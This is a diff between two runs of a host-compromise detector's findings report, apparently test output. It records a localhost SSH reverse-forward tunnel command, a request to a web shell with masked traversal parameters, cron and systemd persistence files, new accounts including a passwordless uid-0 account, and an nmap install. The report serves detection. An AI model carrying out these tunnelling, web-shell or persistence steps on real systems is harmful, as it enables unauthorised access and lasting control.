+      "text": "pid=7026 ppid=1 comm=ssh exe=/usr/bin/ssh cmdline=ssh -f -N -o StrictHostKeyChecking=no -o BatchMode=yes -i /root/.ssh/cc_tunnel -R 127.0.0.1:2222:127.0.0.1:22 root@127.0.0.1 uids=[0, 0, 0, 0] start_time=2026-12-20T17:16:02.200000+00:00 cwd=/root"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:25:12.800000+00:00",
-    "last_seen": "2026-12-18T20:25:12.800000+00:00"
+    "first_seen": "2026-12-20T17:16:02.200000+00:00",
+    "last_seen": "2026-12-20T17:16:02.200000+00:00"
    }
   },
   {
-   "id": "F-42",
+   "id": "F-44",
    "check": "package.changed",
    "variant": "permissions",
    "band": "medium",
@@ -1204,7 +1204,7 @@
    }
   },
   {
-   "id": "F-45",
+   "id": "F-47",
    "check": "persistence.changes",
    "variant": "cron",
    "band": "medium",
@@ -1222,7 +1222,7 @@
     "excerpts": [
      {
       "where": "cron, since the baseline",
-      "text": "added: /etc/cron.d/cc-proof: content_bytes=40 content_sha256=c8956c0d614ee8ac414864866c64b208a55d397523449b744271d5c722dc3a37 ctime=2026-12-18T20:25:10.313019+00:00 gid=0 inode=136080 mode=0644 mtime=2026-12-18T20:25:10.313019+00:00 nlink=1 record=file sha256=c8956c0d614ee8ac414864866c64b208a55d397523449b744271d5c722dc3a37 size…"
+      "text": "added: /etc/cron.d/cc-proof: content_bytes=40 content_sha256=c8956c0d614ee8ac414864866c64b208a55d397523449b744271d5c722dc3a37 ctime=2026-12-20T17:15:59.681772+00:00 gid=0 inode=136677 mode=0644 mtime=2026-12-20T17:15:59.681772+00:00 nlink=1 record=file sha256=c8956c0d614ee8ac414864866c64b208a55d397523449b744271d5c722dc3a37 size…"
      }
     ],
     "uncertain": null,
@@ -1231,7 +1231,7 @@
    }
   },
   {
-   "id": "F-67",
+   "id": "F-53",
    "check": "software.tools",
    "variant": "attack_tool",
    "band": "medium",
@@ -1249,16 +1249,16 @@
     "excerpts": [
      {
       "where": "packages, since the baseline",
-      "text": "added: nmap x86_64: installed=1797625519 manager=pacman version=7.993-2"
+      "text": "added: nmap x86_64: installed=1797786969 manager=pacman version=7.993-2"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:25:19+00:00",
-    "last_seen": "2026-12-18T20:25:19+00:00"
+    "first_seen": "2026-12-20T17:16:09+00:00",
+    "last_seen": "2026-12-20T17:16:09+00:00"
    }
   },
   {
-   "id": "F-68",
+   "id": "F-54",
    "check": "ssh.login",
    "variant": "new_address",
    "band": "medium",
@@ -1276,18 +1276,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T20:25:13",
+      "when": "2026-12-20T17:16:03",
       "where": "auth_journal",
-      "text": "Accepted publickey for root from 127.0.0.1 port 50330 ssh2: ED25519 KEY-3-0000"
+      "text": "Accepted publickey for root from 127.0.0.1 port 56860 ssh2: ED25519 KEY-2-0000"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:25:13.593241+00:00",
-    "last_seen": "2026-12-18T20:25:13.593241+00:00"
+    "first_seen": "2026-12-20T17:16:03.001923+00:00",
+    "last_seen": "2026-12-20T17:16:03.001923+00:00"
    }
   },
   {
-   "id": "F-71",
+   "id": "F-57",
    "check": "web.exploit",
    "variant": "answered",
    "band": "medium",
@@ -1304,18 +1304,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T20:25:15",
+      "when": "2026-12-20T17:16:05",
       "where": "web_logs:/var/log/nginx/access.log",
-      "text": "127.0.0.1 - - [18/Dec/2026:20:25:15 +0000] \"GET /cc-shell.php?c=[MASKED:value]&f=[MASKED:exploit:traversal] HTTP/1.1\" 200 53 \"-\" \"curl/8.23.0\""
+      "text": "127.0.0.1 - - [20/Dec/2026:17:16:05 +0000] \"GET /cc-shell.php?c=[MASKED:value]&f=[MASKED:exploit:traversal] HTTP/1.1\" 200 53 \"-\" \"curl/8.23.0\""
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:25:15.014800+00:00",
-    "last_seen": "2026-12-18T20:25:15.014800+00:00"
+    "first_seen": "2026-12-20T17:16:05.029702+00:00",
+    "last_seen": "2026-12-20T17:16:05.029702+00:00"
    }
   },
   {
-   "id": "F-38",
+   "id": "F-40",
    "check": "net.config",
    "variant": "firewall",
    "band": "medium",
@@ -1359,7 +1359,7 @@
    }
   },
   {
-   "id": "F-41",
+   "id": "F-43",
    "check": "net.tunnel",
    "variant": null,
    "band": "medium",
@@ -1369,25 +1369,25 @@
    "suppressed_by": null,
    "title": "An SSH session listening on a port (a remote forward)",
    "from_host": {
-    "summary": "sshd session (pid 7024) listening on 127.0.0.1 port 2222",
+    "summary": "sshd session (pid 7030) listening on 127.0.0.1 port 2222",
     "entities": [
-     "pid:7024",
+     "pid:7030",
      "program:sshd"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=7024 ppid=7017 comm=sshd-session exe=/usr/lib/ssh/sshd-session cmdline=sshd-session: root uids=[0, 0, 0, 0] start_time=2026-12-18T20:25:12.810000+00:00 cwd=/"
+      "text": "pid=7030 ppid=7022 comm=sshd-session exe=/usr/lib/ssh/sshd-session cmdline=sshd-session: root uids=[0, 0, 0, 0] start_time=2026-12-20T17:16:02.220000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:25:12.810000+00:00",
-    "last_seen": "2026-12-18T20:25:12.810000+00:00"
+    "first_seen": "2026-12-20T17:16:02.220000+00:00",
+    "last_seen": "2026-12-20T17:16:02.220000+00:00"
    }
   },
   {
-   "id": "F-66",
+   "id": "F-52",
    "check": "software.repository",
    "variant": "key",
    "band": "medium",
@@ -1405,7 +1405,7 @@
     "excerpts": [
      {
       "where": "software_files, since the baseline",
-      "text": "changed: /etc/pacman.d/gnupg/pubring.gpg: ctime: 2026-12-18T20:18:56.596000+00:00 → 2026-12-18T20:25:20.146026+00:00; inode: 8746 → 84441; mtime: 2026-12-18T20:18:56.595000+00:00 → 2026-12-18T20:25:20.145026+00:00; sha256: c742b027a00d27168798504361114cfda03693b1217c0bf227141057babe75da → 303ab98d69716840ef861aa6edf7281a5884dcd31021b7e97a9a9e4931b9da99; size: 1375826 → 1376098"
+      "text": "changed: /etc/pacman.d/gnupg/pubring.gpg: ctime: 2026-12-20T17:09:21.096985+00:00 → 2026-12-20T17:16:09.931826+00:00; inode: 8746 → 84441; mtime: 2026-12-20T17:09:21.096985+00:00 → 2026-12-20T17:16:09.931826+00:00; sha256: afff73a40529d8749d85273d0b21f01d397e00bb9f1f08160da3ea3645c60741 → b58588a53f0e0b9664becff74fe6ecdfb1514639d4940081422c1680cde59282; size: 1375826 → 1376098"
      }
     ],
     "uncertain": null,
@@ -1414,35 +1414,7 @@
    }
   },
   {
-   "id": "F-33",
-   "check": "account.log_changes",
-   "variant": "created",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.5363,
-   "suppressed_by": null,
-   "title": "An account or group was changed (from the logs)",
-   "from_host": {
-    "summary": "created: USER-3-0000 UID 1003",
-    "entities": [
-     "account:USER-3-0000"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "when": "2026-12-18T20:25:56",
-      "where": "auth_journal",
-      "text": "new user: name=USER-3-0000, UID=1003, GID=1003, home=/home/USER-3-0000, shell=/bin/bash, from=none"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": "2026-12-18T20:25:56.791665+00:00",
-    "last_seen": "2026-12-18T20:25:56.791665+00:00"
-   }
-  },
-  {
-   "id": "F-43",
+   "id": "F-45",
    "check": "pam.changes",
    "variant": null,
    "band": "medium",
@@ -1469,7 +1441,7 @@
    }
   },
   {
-   "id": "F-44",
+   "id": "F-46",
    "check": "pam.changes",
    "variant": null,
    "band": "medium",
@@ -1496,13 +1468,123 @@
    }
   },
   {
+   "id": "F-34",
+   "check": "account.log_changes",
+   "variant": "created",
+   "band": "medium",
+   "category": "compromise indicator",
+   "new": true,
+   "contribution": 0.3024,
+   "suppressed_by": null,
+   "title": "An account or group was changed (from the logs)",
+   "from_host": {
+    "summary": "created: USER-3-0000 UID 1003",
+    "entities": [
+     "account:USER-3-0000"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "when": "2026-12-20T17:16:46",
+      "where": "auth_journal",
+      "text": "new user: name=USER-3-0000, UID=1003, GID=1003, home=/home/USER-3-0000, shell=/bin/bash, from=none"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T17:16:46.750770+00:00",
+    "last_seen": "2026-12-20T17:16:46.750770+00:00"
+   }
+  },
+  {
+   "id": "F-35",
+   "check": "account.log_changes",
+   "variant": "created",
+   "band": "medium",
+   "category": "compromise indicator",
+   "new": true,
+   "contribution": 0.3024,
+   "suppressed_by": null,
+   "title": "An account or group was changed (from the logs)",
+   "from_host": {
+    "summary": "created: USER-4-0000 UID 1004",
+    "entities": [
+     "account:USER-4-0000"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "when": "2026-12-20T17:16:49",
+      "where": "auth_journal",
+      "text": "new user: name=USER-4-0000, UID=1004, GID=1004, home=/home/USER-4-0000, shell=/bin/bash, from=none"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T17:16:49.719095+00:00",
+    "last_seen": "2026-12-20T17:16:49.719095+00:00"
+   }
+  },
+  {
+   "id": "F-49",
+   "check": "persistence.changes",
+   "variant": "systemd",
+   "band": "medium",
+   "category": "compromise indicator",
+   "new": true,
+   "contribution": 0.3024,
+   "suppressed_by": null,
+   "title": "A new systemd file",
+   "from_host": {
+    "summary": "/etc/systemd/system/cc-proof.service",
+    "entities": [
+     "path:/etc/systemd/system/cc-proof.service"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "systemd, since the baseline",
+      "text": "added: /etc/systemd/system/cc-proof.service: content_bytes=62 content_sha256=37b323f73326896159d5b81ac06e6e53660073a9d5cff42707a5e9d7e09d0eff ctime=2026-12-20T17:15:59.681772+00:00 gid=0 inode=84425 mode=0644 mtime=2026-12-20T17:15:59.681772+00:00 nlink=1 record=file sha256=37b323f73326896159d5b81ac06e6e53660073a9d5cff42707a5e9d7e09d0eff size=…"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-50",
+   "check": "persistence.changes",
+   "variant": "systemd",
+   "band": "medium",
+   "category": "compromise indicator",
+   "new": true,
+   "contribution": 0.3024,
+   "suppressed_by": null,
+   "title": "A new systemd file",
+   "from_host": {
+    "summary": "/etc/systemd/system/cc-proof.timer",
+    "entities": [
+     "path:/etc/systemd/system/cc-proof.timer"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "systemd, since the baseline",
+      "text": "added: /etc/systemd/system/cc-proof.timer: content_bytes=59 content_sha256=f2aa6edd5f7d59624169dbd750824e59d6c18281973594eca45512c4a0995fd0 ctime=2026-12-20T17:15:59.681772+00:00 gid=0 inode=84432 mode=0644 mtime=2026-12-20T17:15:59.681772+00:00 nlink=1 record=file sha256=f2aa6edd5f7d59624169dbd750824e59d6c18281973594eca45512c4a0995fd0 size=…"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
    "id": "F-29",
    "check": "account.changes",
    "variant": "new",
    "band": "medium",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.231,
+   "contribution": 0.1733,
    "suppressed_by": null,
    "title": "A new account",
    "from_host": {
@@ -1514,7 +1596,7 @@
     "excerpts": [
      {
       "where": "accounts, since the baseline",
-      "text": "added: USER-1-0000: gid=0 home=/home/USER-1-0000 password={'status': 'shadowed'} shadow_last_change=2026-12-18 shadow_last_change_days=20805 shadow_status=no_password shell=/bin/bash uid=0"
+      "text": "added: USER-1-0000: gid=0 home=/home/USER-1-0000 password={'status': 'shadowed'} shadow_last_change=2026-12-20 shadow_last_change_days=20807 shadow_status=no_password shell=/bin/bash uid=0"
      }
     ],
     "uncertain": null,
@@ -1529,7 +1611,7 @@
    "band": "medium",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.231,
+   "contribution": 0.1733,
    "suppressed_by": null,
    "title": "A new account",
    "from_host": {
@@ -1541,7 +1623,7 @@
     "excerpts": [
      {
       "where": "accounts, since the baseline",
-      "text": "added: USER-3-0000: gid=1003 home=/home/USER-3-0000 password={'status': 'shadowed'} shadow_last_change=2026-12-18 shadow_last_change_days=20805 shadow_status=no_password shell=/bin/bash uid=1003"
+      "text": "added: USER-3-0000: gid=1003 home=/home/USER-3-0000 password={'status': 'shadowed'} shadow_last_change=2026-12-20 shadow_last_change_days=20807 shadow_status=no_password shell=/bin/bash uid=1003"
      }
     ],
     "uncertain": null,
@@ -1556,7 +1638,34 @@
    "band": "medium",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.231,
+   "contribution": 0.1733,
+   "suppressed_by": null,
+   "title": "A new account",
+   "from_host": {
+    "summary": "USER-4-0000 (UID 1004, shell /bin/bash)",
+    "entities": [
+     "account:USER-4-0000"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "accounts, since the baseline",
+      "text": "added: USER-4-0000: gid=1004 home=/home/USER-4-0000 password={'status': 'shadowed'} shadow_last_change=2026-12-20 shadow_last_change_days=20807 shadow_status=no_password shell=/bin/bash uid=1004"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-32",
+   "check": "account.changes",
+   "variant": "new",
+   "band": "medium",
+   "category": "compromise indicator",
+   "new": true,
+   "contribution": 0.1733,
    "suppressed_by": null,
    "title": "A new account",
    "from_host": {
@@ -1568,7 +1677,7 @@
     "excerpts": [
      {
       "where": "accounts, since the baseline",
-      "text": "added: www-data: gid=958 home=/home/www-data password={'status': 'shadowed'} shadow_last_change=2026-12-18 shadow_last_change_days=20805 shadow_status=no_password shell=/usr/sbin/nologin uid=959"
+      "text": "added: www-data: gid=958 home=/home/www-data password={'status': 'shadowed'} shadow_last_change=2026-12-20 shadow_last_change_days=20807 shadow_status=no_password shell=/usr/sbin/nologin uid=959"
      }
     ],
     "uncertain": null,
@@ -1577,7 +1686,7 @@
    }
   },
   {
-   "id": "F-46",
+   "id": "F-48",
    "check": "persistence.changes",
    "variant": "hooks",
    "band": "medium",
@@ -1595,7 +1704,7 @@
     "excerpts": [
      {
       "where": "hooks, since the baseline",
-      "text": "changed: /etc/pacman.conf: content_bytes: 676 → 756; content_sha256: f8a4933a4d58b0935cc660da888cda2b4246c3c0926464d3e2e0e432c9354d70 → afbe60e7f79f2dfdff3ef3577ad1e20db4d88a157ab9c7d88bc81f55afa9e33b; ctime: 2026-12-18T20:21:01.155296+00:00 → 2026-12-18T20:25:20.056587+00:00; inode: 35 → 84403; mtime: 2026-12-18T20:21:01.155296+00:00 → 2026-12-18T20:25:20.056587+00:00; size: 676 → 756"
+      "text": "changed: /etc/pacman.conf: content_bytes: 676 → 756; content_sha256: f8a4933a4d58b0935cc660da888cda2b4246c3c0926464d3e2e0e432c9354d70 → afbe60e7f79f2dfdff3ef3577ad1e20db4d88a157ab9c7d88bc81f55afa9e33b; ctime: 2026-12-20T17:11:30.212002+00:00 → 2026-12-20T17:16:09.818415+00:00; inode: 35 → 84403; mtime: 2026-12-20T17:11:30.212002+00:00 → 2026-12-20T17:16:09.818415+00:00; size: 676 → 756"
      }
     ],
     "uncertain": null,
@@ -1604,7 +1713,7 @@
    }
   },
   {
-   "id": "F-65",
+   "id": "F-51",
    "check": "software.repository",
    "variant": "repository",
    "band": "medium",
@@ -1622,502 +1731,16 @@
     "excerpts": [
      {
       "where": "software_files, since the baseline",
-      "text": "changed: /etc/pacman.conf: content_bytes: 676 → 756; content_sha256: f8a4933a4d58b0935cc660da888cda2b4246c3c0926464d3e2e0e432c9354d70 → afbe60e7f79f2dfdff3ef3577ad1e20db4d88a157ab9c7d88bc81f55afa9e33b; ctime: 2026-12-18T20:21:01.155296+00:00 → 2026-12-18T20:25:20.056587+00:00; inode: 35 → 84403; mtime: 2026-12-18T20:21:01.155296+00:00 → 2026-12-18T20:25:20.056587+00:00; size: 676 → 756"
+      "text": "changed: /etc/pacman.conf: content_bytes: 676 → 756; content_sha256: f8a4933a4d58b0935cc660da888cda2b4246c3c0926464d3e2e0e432c9354d70 → afbe60e7f79f2dfdff3ef3577ad1e20db4d88a157ab9c7d88bc81f55afa9e33b; ctime: 2026-12-20T17:11:30.212002+00:00 → 2026-12-20T17:16:09.818415+00:00; inode: 35 → 84403; mtime: 2026-12-20T17:11:30.212002+00:00 → 2026-12-20T17:16:09.818415+00:00; size: 676 → 756"
      }
     ],
     "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-47",
-   "check": "persistence.changes",
-   "variant": "systemd",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0693,
-   "suppressed_by": null,
-   "title": "A new systemd file",
-   "from_host": {
-    "summary": "/etc/systemd/system/cc-proof.service",
-    "entities": [
-     "path:/etc/systemd/system/cc-proof.service"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "systemd, since the baseline",
-      "text": "added: /etc/systemd/system/cc-proof.service: content_bytes=62 content_sha256=37b323f73326896159d5b81ac06e6e53660073a9d5cff42707a5e9d7e09d0eff ctime=2026-12-18T20:25:10.313019+00:00 gid=0 inode=84425 mode=0644 mtime=2026-12-18T20:25:10.313019+00:00 nlink=1 record=file sha256=37b323f73326896159d5b81ac06e6e53660073a9d5cff42707a5e9d7e09d0eff size=…"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-48",
-   "check": "persistence.changes",
-   "variant": "systemd",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0693,
-   "suppressed_by": null,
-   "title": "A new systemd file",
-   "from_host": {
-    "summary": "/etc/systemd/system/cc-proof.timer",
-    "entities": [
-     "path:/etc/systemd/system/cc-proof.timer"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "systemd, since the baseline",
-      "text": "added: /etc/systemd/system/cc-proof.timer: content_bytes=59 content_sha256=f2aa6edd5f7d59624169dbd750824e59d6c18281973594eca45512c4a0995fd0 ctime=2026-12-18T20:25:10.313019+00:00 gid=0 inode=84432 mode=0644 mtime=2026-12-18T20:25:10.313019+00:00 nlink=1 record=file sha256=f2aa6edd5f7d59624169dbd750824e59d6c18281973594eca45512c4a0995fd0 size=…"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-49",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.bash_logout",
-    "entities": [
-     "path:/home/USER-3-0000/.bash_logout"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.bash_logout: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.526020+00:00 gid=1003 home=/home/USER-3-0000 inode=931052 mode=0644 mtime=2026-09-15T19:47:19+00:00 record=home_startup_file sha256=4330edf340394d0dae50afb04ac2a621f106fe67fb634ec81c4bfb98be2a1eb5 size=21 type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-50",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.bash_profile",
-    "entities": [
-     "path:/home/USER-3-0000/.bash_profile"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.bash_profile: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.551019+00:00 gid=1003 home=/home/USER-3-0000 inode=931170 mode=0644 mtime=2026-09-15T19:47:19+00:00 record=home_startup_file sha256=e149407c2bee17779caec70a7edd3d0000d172e7e4347429b80cb4d55bcec9c2 size=57 type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-51",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.bashrc",
-    "entities": [
-     "path:/home/USER-3-0000/.bashrc"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.bashrc: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.527020+00:00 gid=1003 home=/home/USER-3-0000 inode=931053 mode=0644 mtime=2026-12-18T20:19:15.487358+00:00 record=home_startup_file sha256=d78bd5405919c9c0d9aa5a3db47696286aa9c9d0a1c759785719054605da9a4b size=592 type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-52",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop",
-    "entities": [
-     "path:/home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.545020+00:00 gid=1003 home=/home/USER-3-0000 inode=931144 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-53",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
-    "entities": [
-     "path:/home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.546020+00:00 gid=1003 home=/home/USER-3-0000 inode=931145 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-54",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.config/autostart/print-applet.desktop",
-    "entities": [
-     "path:/home/USER-3-0000/.config/autostart/print-applet.desktop"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/autostart/print-applet.desktop: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.546020+00:00 gid=1003 home=/home/USER-3-0000 inode=931146 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-55",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.config/hypr/.luarc.json",
-    "entities": [
-     "path:/home/USER-3-0000/.config/hypr/.luarc.json"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/hypr/.luarc.json: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.546020+00:00 gid=1003 home=/home/USER-3-0000 inode=931149 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=b43ec8c97504a15e5df594dbb0a833b94c2a5270320c75ece5644db91585d9d6 size=159 startup_dir=.config/hypr type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-56",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.config/hypr/autostart.lua",
-    "entities": [
-     "path:/home/USER-3-0000/.config/hypr/autostart.lua"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/hypr/autostart.lua: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.547019+00:00 gid=1003 home=/home/USER-3-0000 inode=931152 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=907eddc68deabc3ecb5c3337bf76ebb90a7603052e203ac35e50235348a5b65d size=65 startup_dir=.config/hypr type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-57",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.config/hypr/bindings.lua",
-    "entities": [
-     "path:/home/USER-3-0000/.config/hypr/bindings.lua"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/hypr/bindings.lua: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.547019+00:00 gid=1003 home=/home/USER-3-0000 inode=931151 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=cacd3c26faab5ac4b31ec8819675db191b0680eb28fe99f88aa40ca2dc283214 size=1166 startup_dir=.config/hypr type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
     "first_seen": null,
     "last_seen": null
    }
   },
   {
    "id": "F-58",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.config/hypr/hyprland.lua",
-    "entities": [
-     "path:/home/USER-3-0000/.config/hypr/hyprland.lua"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/hypr/hyprland.lua: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.548019+00:00 gid=1003 home=/home/USER-3-0000 inode=931153 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=6075f84ab2524cae386be248667033bc44f01c4128f1640ae2c2de18c9fecc2f size=1162 startup_dir=.config/hypr type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-59",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
